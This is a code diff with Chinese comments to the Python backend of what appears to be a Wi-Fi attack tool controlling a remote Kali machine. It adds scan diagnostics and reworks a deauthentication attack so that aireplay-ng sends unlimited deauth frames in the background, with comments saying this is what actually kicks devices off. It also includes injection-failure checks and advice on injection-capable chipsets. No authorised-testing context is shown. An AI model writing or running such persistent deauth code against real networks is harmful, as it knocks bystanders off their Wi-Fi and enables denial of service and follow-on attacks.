@@ -341,10 +341,18 @@ class Api:
                     try:
                         _, ls_out, _ = core.execute_remote(f"ls -la {core.WORK_DIR}/scan-* 2>&1", timeout=10)
                         _, head_csv, _ = core.execute_remote(f"head -30 {core.WORK_DIR}/scan-01.csv 2>&1", timeout=10)
+                        # 关键：读 airodump-ng 运行日志，看网卡实际状态/报错
+                        _, airodump_log, _ = core.execute_remote(f"cat {core.WORK_DIR}/logs/scan_airodump.log 2>&1 | tail -30", timeout=10)
+                        # 网卡实际状态
+                        _, iw_info, _ = core.execute_remote(f"iw dev {mon} info 2>&1", timeout=10)
+                        # 网卡支持的信道列表（判断是不是只支持 2.4G）
+                        _, freq_info, _ = core.execute_remote(f"iw dev {mon} info 2>&1; i list 2>/dev/null | head -5", timeout=10)
                         diag = "=== 诊断信息 ===\n"
-                        diag += f"网卡: {mon}  频段: {band_list}  时长: {duration}s/轮\n"
+                        diag += f"网卡: {mon}  频段: {band_list}  时长: {duration}s/轮\n\n"
+                        diag += f"--- 网卡实际状态 (iw dev info) ---\n{iw_info or '(空)'}\n\n"
                         diag += f"--- CSV 文件列表 ---\n{ls_out or '(空)'}\n\n"
-                        diag += f"--- scan-01.csv 前30行 ---\n{head_csv or '(空)'}\n"
+                        diag += f"--- scan-01.csv 前30行 ---\n{head_csv or '(空)'}\n\n"
+                        diag += f"--- airodump-ng 运行日志 (tail 30) ---\n{airodump_log or '(空)'}\n"
                         set_state("scan", running=False, done=True, ok=False,
                                   message=f"扫描完成但未发现任何 Wi-Fi。\n\n{diag}",
                                   progress="0 个网络")
@@ -408,36 +416,101 @@ class Api:
                               message=f"锁定信道 {channel} 失败", progress="失败")
                     return
 
-                set_state("deauth", progress=f"信道 {channel} 已锁定，启动 aireplay-ng...")
+                set_state("deauth", progress=f"信道 {channel} 已锁定，启动 aireplay-ng 持续 deauth...")
 
-                # 构造 aireplay-ng 命令（每次发 1 个帧，每秒刷新）
-                args = f"-0 1 -D -a {bssid}"
+                # 构造 aireplay-ng 命令
+                # --deauth 0 = 无限发（踢设备的关键，之前发1个帧根本踢不下去）
+                # -D = 不显示 SSID（避免干扰）
+                cmd_parts = ["aireplay-ng", "--deauth", "0", "-D", "-a", bssid]
                 if client_mac:
-                    args += f" -c {client_mac}"
+                    cmd_parts.extend(["-c", client_mac])
+                cmd_parts.append(mon)
+                aireplay_cmd = " ".join(cmd_parts)
 
-                # 直接同步跑 aireplay-ng，每次发 5 个就退出，循环直到停止
-                total_sent = 0
+                # 先清掉残留
+                core.execute_remote("pkill -9 -f aireplay-ng 2>/dev/null; sleep 1", True, timeout=10)
+
+                # 再次确认信道锁定（aireplay-ng 需要在 AP 的信道上才能发）
+                core.lock_channel(channel)
+
+                # 后台启动 aireplay-ng（nohup，无限发）
+                # stdbuf -oL 强制行缓冲，否则日志文件一直是空的（输出被缓冲）
+                log_file = f"{core.WORK_DIR}/logs/deauth.log"
+                wrapped = f"stdbuf -oL -eL nohup bash -c \"{aireplay_cmd}\" > {log_file} 2>&1 & echo PID=$!"
+                rc, out, err = core.execute_remote(wrapped, True, timeout=15)
+
+                pid = ""
+                for line in (out or "").splitlines():
+                    if "PID=" in line:
+                        pid = line.split("=")[-1].strip()
+                        break
+                if not pid:
+                    _, pgrep_out, _ = core.execute_remote("pgrep -f aireplay-ng | head -1", timeout=5)
+                    pid = (pgrep_out or "").strip().splitlines()[-1].strip() if pgrep_out.strip() else ""
+
+                if not pid.isdigit():
+                    _, err_log, _ = core.execute_remote(f"cat {log_file} 2>&1", timeout=5)
+                    set_state("deauth", running=False, done=True, ok=False,
+                              message=f"启动 aireplay-ng 失败。\n\n--- 日志 ---\n{err_log or err or out}",
+                              progress="启动失败")
+                    return
+
+                # 启动后等 4 秒让 aireplay-ng 完成初始化（注入测试）
+                set_state("deauth", progress=f"deauth 启动中 (PID {pid})，等待注入测试...")
+                __import__('time').sleep(4)
+
+                # 读完整日志，检测注入是否成功
+                _, full_log, _ = core.execute_remote(f"cat {log_file} 2>&1", timeout=5)
+                full_log = (full_log or "").strip()
+                log_lower = full_log.lower()
+
+                # 注入失败的典型关键词
+                injection_broken = any(kw in log_lower for kw in [
+                    "injection might be broken", "no such device", "failed",
+                    "ioctl", "not associated", "are you root", "operation not permitted"
+                ])
+
+                if injection_broken:
+                    # 注入失败，kill 并报错
+                    core.execute_remote(f"kill {pid} 2>/dev/null; pkill -9 -f aireplay-ng 2>/dev/null", True, timeout=10)
+                    set_state("deauth", running=False, done=True, ok=False,
+                              message=f"deauth 注入失败（网卡可能不支持注入）。\n\n"
+                                      f"目标AP: {bssid}\n信道: {channel}\n网卡: {mon}\n\n"
+                                      f"--- aireplay-ng 完整日志 ---\n{full_log or '(空)'}\n\n"
+                                      f"常见原因：\n"
+                                      f"1. USB网卡芯片不支持注入（需 Atheros AR9271 / RTL8812AU）\n"
+                                      f"2. 网卡没真正直通给Kali\n"
+                                      f"3. 驱动问题（在Kali终端手动跑: sudo aireplay-ng --test {mon} 看是否注入正常）",
+                              progress="注入失败")
+                    return
+
+                set_state("deauth", progress=f"deauth 运行中 (PID {pid})，持续发包...")
+
+                # 轮询状态，等停止
                 start_time = __import__('time').time()
-                core.execute_remote("pkill -f aireplay-ng 2>/dev/null", True, timeout=10)
-
                 while not stop_flags.get("deauth"):
                     if duration and (__import__('time').time() - start_time) >= duration:
                         break
-                    # 跑一轮 aireplay-ng（发 5 个 deauth 帧）
-                    cmd = f"aireplay-ng {args} {mon} 2>&1"
-                    rc, out, err = core.execute_remote(cmd, True, timeout=15)
-                    sent = (out or "").count("Sending")
-                    total_sent += sent
                     elapsed = int(__import__('time').time() - start_time)
+                    # 每 5 秒读一次完整日志（不只是 tail，看有没有新报错）
+                    _, log_full, _ = core.execute_remote(f"cat {log_file} 2>/dev/null", timeout=5)
                     set_state("deauth",
-                              progress=f"已持续 {elapsed}s ｜ 本轮发送 {sent} 组 ｜ 累计 {total_sent} 组",
-                              log=(out or "")[-400:])
+                              progress=f"已持续 {elapsed}s ｜ deauth 持续发包中...",
+                              log=(log_full or "")[-600:])
+                    __import__('time').sleep(3)
 
-                # 停止
-                core.execute_remote("pkill -f aireplay-ng 2>/dev/null", True, timeout=10)
-                set_state("deauth", running=False, done=True, ok=True,
-                          message=f"deauth 已停止。共发送 {total_sent} 组帧。",
-                          progress=f"完成，发送 {total_sent} 组")
+                # 停止：kill aireplay-ng
+                core.execute_remote(f"kill {pid} 2>/dev/null; pkill -9 -f aireplay-ng 2>/dev/null", True, timeout=10)
+                stopped = stop_flags.get("deauth", False)
+                elapsed = int(__import__('time').time() - start_time)
+                if stopped:
+                    set_state("deauth", running=False, done=True, ok=True,
+                              message=f"已手动停止 deauth。持续 {elapsed}s。",
+                              progress="已停止")
+                else:
+                    set_state("deauth", running=False, done=True, ok=True,
+                              message=f"deauth 完成。持续 {elapsed}s。",
+                              progress="完成")
             except Exception as e:
                 import traceback
                 set_state("deauth", running=False, done=True, ok=False,
